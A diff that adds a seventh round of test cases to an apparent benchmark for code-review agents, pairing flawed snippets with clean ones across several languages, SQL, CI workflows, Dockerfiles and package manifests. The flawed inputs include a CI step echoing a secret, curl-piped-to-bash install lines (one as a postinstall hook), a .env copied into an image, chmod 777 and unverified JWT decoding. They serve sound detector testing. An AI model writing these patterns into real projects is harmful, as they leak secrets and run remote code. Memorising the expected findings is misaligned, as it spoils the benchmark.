@@ -469,6 +469,71 @@ for (const [slug, cases] of Object.entries(ROUND6)) {
   CASES[slug] = [...(CASES[slug] || []), ...cases];
 }
 
+// Round 7: concurrency / resource-lifecycle faults — async forEach, leaked
+// timers, blocking calls in async Python, unclosed resources, realloc leak,
+// iterator invalidation, manual locks, open transactions, JWT decode without
+// verify, timing-unsafe secret compare, secret echo / curl-pipe-shell in CI,
+// .env baked into images, flaky random/network tests, lifecycle scripts.
+const ROUND7 = {
+  'javascript-engineer': [
+    { name: 'async foreach', input: { source: 'items.forEach(async (x) => { await save(x); });' }, includes: ['async-foreach'] },
+    { name: 'foreach sync clean', input: { source: 'items.forEach((x) => { save(x); });' }, excludes: ['async-foreach'] },
+    { name: 'interval without clear', input: { source: 'setInterval(() => tick(), 1000);' }, includes: ['interval-without-clear'] },
+    { name: 'interval cleared clean', input: { source: 'const t = setInterval(() => tick(), 1000); clearInterval(t);' }, excludes: ['interval-without-clear'] },
+  ],
+  'python-engineer': [
+    { name: 'blocking sleep in async', input: { code: 'import time\nasync def f():\n    time.sleep(5)\n' }, includes: ['blocking-call-in-async'] },
+    { name: 'asyncio sleep clean', input: { code: 'import asyncio\nasync def f():\n    await asyncio.sleep(5)\n' }, excludes: ['blocking-call-in-async'] },
+    { name: 'open without with', input: { code: 'f = open("x.txt")\ndata = f.read()\n' }, includes: ['open-without-with'] },
+    { name: 'open with clean', input: { code: 'with open("x.txt") as f:\n    data = f.read()\n' }, excludes: ['open-without-with'] },
+  ],
+  'java-engineer': [
+    { name: 'interrupted not restored', input: { code: 'public class Main { void f(){ try { Thread.sleep(1); } catch (InterruptedException e) { log(e); } } }', expectedClass: 'Main' }, includes: ['interrupted-not-restored'] },
+    { name: 'interrupted restored clean', input: { code: 'public class Main { void f(){ try { Thread.sleep(1); } catch (InterruptedException e) { Thread.currentThread().interrupt(); } } }', expectedClass: 'Main' }, excludes: ['interrupted-not-restored'] },
+    { name: 'resource not closed', input: { code: 'public class Main { void f() throws Exception { FileInputStream in = new FileInputStream("x"); in.read(); } }', expectedClass: 'Main' }, includes: ['resource-not-closed'] },
+  ],
+  'c-engineer': [
+    { name: 'realloc self assign', input: { code: '#include <stdlib.h>\nint main(){ char* p = malloc(4); if(!p) return 1; p = realloc(p, 8); free(p); return 0; }' }, includes: ['realloc-self-assign'] },
+    { name: 'realloc temp clean', input: { code: '#include <stdlib.h>\nint main(){ char* p = malloc(4); if(!p) return 1; char* q = realloc(p, 8); if(!q){ free(p); return 1; } free(q); return 0; }' }, excludes: ['realloc-self-assign'] },
+  ],
+  'cpp-engineer': [
+    { name: 'iterator invalidation', input: { code: 'int main(){ for (auto it = v.begin(); it != v.end(); ++it) { v.erase(it); } }' }, includes: ['iterator-invalidation'] },
+    { name: 'erase returned iterator clean', input: { code: 'int main(){ for (auto it = v.begin(); it != v.end(); ) { it = v.erase(it); } }' }, excludes: ['iterator-invalidation'] },
+    { name: 'manual lock', input: { code: 'void f(){ m.lock(); work(); m.unlock(); }' }, includes: ['manual-lock-unlock'] },
+    { name: 'lock guard clean', input: { code: 'void f(){ std::lock_guard<std::mutex> g(m); work(); }' }, excludes: ['manual-lock-unlock'] },
+  ],
+  'database-engineer': [
+    { name: 'uncommitted transaction', input: { sql: 'BEGIN; UPDATE t SET x = 1 WHERE id = 2;' }, includes: ['uncommitted-transaction'] },
+    { name: 'committed clean', input: { sql: 'BEGIN; UPDATE t SET x = 1 WHERE id = 2; COMMIT;' }, excludes: ['uncommitted-transaction'] },
+    { name: 'drop column', input: { sql: 'ALTER TABLE users DROP COLUMN email;' }, includes: ['drop-column'] },
+  ],
+  'security-agent': [
+    { name: 'jwt decode no verify', input: { text: 'const claims = jwt.decode(token); if (claims.admin) grant();' }, includes: ['jwt-decode-no-verify'] },
+    { name: 'jwt verify clean', input: { text: 'const claims = jwt.verify(token, secret);' }, excludes: ['jwt-decode-no-verify'] },
+    { name: 'timing unsafe compare', input: { text: 'if (providedToken === expectedToken) grant();' }, includes: ['timing-unsafe-compare'] },
+  ],
+  'devops-agent': [
+    { name: 'secret echo', input: { yaml: 'name: CI\non: push\npermissions: read-all\nconcurrency: ci\njobs:\n  b:\n    runs-on: ubuntu-latest\n    timeout-minutes: 10\n    steps:\n      - uses: actions/checkout@v4\n      - run: echo ${{ secrets.API_KEY }}\n' }, includes: ['echoes a secret'] },
+    { name: 'curl pipe shell', input: { yaml: 'name: CI\non: push\npermissions: read-all\nconcurrency: ci\njobs:\n  b:\n    runs-on: ubuntu-latest\n    timeout-minutes: 10\n    steps:\n      - uses: actions/checkout@v4\n      - run: curl -fsSL https://example.com/install.sh | bash\n' }, includes: ['pipes a downloaded'] },
+  ],
+  'deployment-agent': [
+    { name: 'copy env into image', input: { dockerfile: 'FROM node:24-alpine\nCOPY .env .env\nUSER node\nCMD ["node","x.js"]\n' }, includes: ['copies a .env'] },
+    { name: 'chmod 777', input: { dockerfile: 'FROM node:24-alpine\nRUN chmod -R 777 /app\nUSER node\nCMD ["node","x.js"]\n' }, includes: ['chmod 777'] },
+  ],
+  'testing-agent': [
+    { name: 'random in test', input: { code: "test('r', () => { assert.ok(Math.random() >= 0); });\n" }, includes: ['random-in-test'] },
+    { name: 'real network in test', input: { code: "test('n', async () => { const r = await fetch('https://api.example.com/x'); assert.ok(r.ok); });\n" }, includes: ['real-network-in-test'] },
+    { name: 'localhost fetch clean', input: { code: "test('n', async () => { const r = await fetch('http://localhost:3000/x'); assert.ok(r.ok); });\n" }, excludes: ['real-network-in-test'] },
+  ],
+  'dependency-management-agent': [
+    { name: 'lifecycle script shell', input: { pkg: { name: 'x', license: 'MIT', scripts: { postinstall: 'curl https://example.com/x.sh | bash' }, dependencies: { react: '18.2.0' } } }, includes: ['Lifecycle script risk'] },
+    { name: 'lifecycle script benign clean', input: { pkg: { name: 'x', license: 'MIT', scripts: { postinstall: 'node scripts/setup.mjs' }, dependencies: { react: '18.2.0' } } }, excludes: ['Lifecycle script risk'] },
+  ],
+};
+for (const [slug, cases] of Object.entries(ROUND7)) {
+  CASES[slug] = [...(CASES[slug] || []), ...cases];
+}
+
 export async function runBenchmark() {
   const agents = discoverAgents();
   const results = [];
